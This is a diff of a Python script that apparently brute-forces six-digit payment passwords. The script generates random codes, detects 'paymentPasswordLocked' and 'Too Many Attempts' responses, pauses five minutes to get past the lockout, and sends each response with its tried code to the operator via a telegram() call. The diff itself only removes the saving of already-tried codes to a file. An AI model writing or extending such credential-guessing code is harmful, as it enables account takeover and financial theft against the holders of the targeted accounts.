@@ -3,21 +3,6 @@ import random
 import json
 import time
 import sys
-
-filename = "checked_keys.txt"
-
-def downloadKeysFile():
-    try:
-        with open(filename, 'r') as file:
-            lines = file.read().split()
-            return set(lines)
-    except Exception as e:
-        return None
-
-def uploadFileKeys(keys: set):
-    if keys is None: return
-    with open(filename, 'w') as file:
-        for key in keys: file.write(key + '\n')
     
 def genKey():
     number = random.randint(100000, 999999)
@@ -95,7 +80,6 @@ def run(key, keys, req: list):
         err = ("auth.errors.paymentPasswordLocked", "Too Many Attempts.")
         if msg == err[0] or msg == err[1]: 
             req[0] = 5 * 60
-            uploadFileKeys(keys)
             return True
         else:
             req[0] = 0
@@ -103,7 +87,7 @@ def run(key, keys, req: list):
             telegram(f"{msg} {key}")
             return False
 
-keys = downloadKeysFile()
+keys = {}
 req = [0, time.time()] #[limit, startTime]
 lock = False
 
